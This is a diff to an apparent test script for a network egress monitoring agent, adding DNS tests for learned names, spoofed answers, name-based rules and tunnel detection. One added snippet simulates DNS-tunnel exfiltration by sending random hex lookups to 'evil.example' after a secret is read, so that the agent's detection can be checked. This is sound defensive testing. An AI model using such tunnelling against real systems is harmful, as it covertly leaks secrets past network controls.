@@ -142,7 +142,8 @@ agent = None
 
 
 def config(mode, extra=""):
-    return f'mode = "{mode}"\nmanage_ports = [7022]\n' + BASE + extra
+    top, rest = (extra, "") if extra.startswith("dns_") else ("", extra)
+    return f'mode = "{mode}"\nmanage_ports = [7022]\n' + top + BASE + rest
 
 
 def start(mode, extra="", keep=False):
@@ -358,6 +359,58 @@ check("control: junk input is rejected, agent survives", b"error" in s.recv(999)
 tcp = {l.split()[9] for f in ("tcp", "tcp6", "udp", "udp6") for l in open(f"/proc/{agent.pid}/net/{f}").readlines()[1:]}
 fds = {os.readlink(f"/proc/{agent.pid}/fd/{f}") for f in os.listdir(f"/proc/{agent.pid}/fd")}
 check("control: agent has no network sockets open", not any(f"socket:[{i}]" in fds for i in tcp))
+
+# ---------- name lookups ----------
+open(f"{T}/resolv.conf", "w").write(f"nameserver {OUT}\n")
+sh(f"mount --bind {T}/resolv.conf $(readlink -f /etc/resolv.conf)")
+ASK = f"""
+def ask(name, server='{OUT}'):
+    u=socket.socket(10 if ':' in server else 2,2); u.settimeout(.1)
+    q=b'\\0\\7\\1\\0\\0\\1\\0\\0\\0\\0\\0\\0'+b''.join(bytes([len(l)])+l.encode() for l in name.split('.'))+b'\\0\\0\\1\\0\\1'
+    u.sendto(q,(server,53)); return socket.inet_ntoa(u.recv(999)[-4:])
+"""
+NAMED = f"""
+[[rule]]
+name = "by name"
+who = {{ any = true }}
+where = {{ host = "late.example.test", port = {BAD} }}
+"""
+TUNNEL = "for i in range(40):\n try: ask(os.urandom(20).hex()+'.evil.example')\n except OSError: pass\n"
+
+
+def tunnels(severity):
+    return lambda: [i for i in incidents() if i["severity"] == severity and any("evil.example" in d for d in i["destinations"])]
+
+
+start("learn")
+run(ASK + f"ask('files.example.test')\n" + send(BAD))
+check("dns: learned destinations show names", until(lambda: any(x["dest"] == f"files.example.test:{BAD} (tcp)" for x in ask("learned")["learned"])), ask("learned"))
+run(ASK + "ask('fake.example.test','fd77::2')\n" + send(BAD))
+check("dns: an answer from a server that isn't configured is ignored", not any("fake" in x["dest"] for x in ask("learned")["learned"]))
+run(ASK + TUNNEL * 3)
+check("dns: heavy encoded lookups by a clean program are a warning", until(tunnels("warning")))
+start("guard")
+before = got.get(53, 0)
+run(READ + ASK + "ask('login.example.test')")
+run(READ + ASK + TUNNEL)
+time.sleep(0.3)
+leaked = got.get(53, 0) - before
+print(f"--    {leaked} of 40 tunnel lookups got out")
+check("dns: tunnel after reading a secret is a critical incident", until(tunnels("critical")))
+check("dns: and it is cut off early", 0 < leaked < 15, f"{leaked} of 40 lookups got out")
+check("dns: ordinary lookups after reading a secret are fine", not any("login" in d for i in incidents() for d in i["destinations"]))
+r = run(READ + ASK + "print(ask('other.example.test'))")
+check("dns: another process that read the secret can still look up names", OUT in r.stdout, r.stderr[-200:])
+start("guard", 'dns_ignore = ["evil.example"]\n')
+run(READ + ASK + TUNNEL)
+time.sleep(0.5)
+check("dns: ignored domains stay quiet", not tunnels("critical")())
+start("enforce", NAMED)
+nothing_leaves("dns: a rule by name allows nothing before the name is known", send(BAD))
+check("dns: and status says so", any("late.example.test" in p for p in ask("status")["status"]["problems"]))
+run(ASK + "ask('late.example.test')")
+arrives("dns: a rule by name accepts an address the moment it is answered", BAD, send(BAD))
+sh("umount $(readlink -f /etc/resolv.conf)")
 
 # ---------- flood ----------
 start("learn")
